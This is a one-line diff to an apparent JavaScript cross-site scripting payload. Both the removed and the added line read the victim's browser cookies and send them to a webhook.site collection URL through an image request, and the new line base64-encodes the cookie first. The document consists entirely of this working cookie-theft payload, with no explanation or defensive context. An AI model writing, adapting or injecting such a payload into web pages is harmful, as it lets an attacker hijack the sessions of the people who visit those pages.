@@ -1,1 +1,1 @@
-new Image().src = 'https://webhook.site/61ac78bc-8fba-468c-a22c-eccb031abc9a?c=' + document.cookie;
+x = new Image(); x.src = 'https://webhook.site/35ed1550-0dc9-4cae-a6e9-138052dad9ce?data='+btoa(document.cookie);
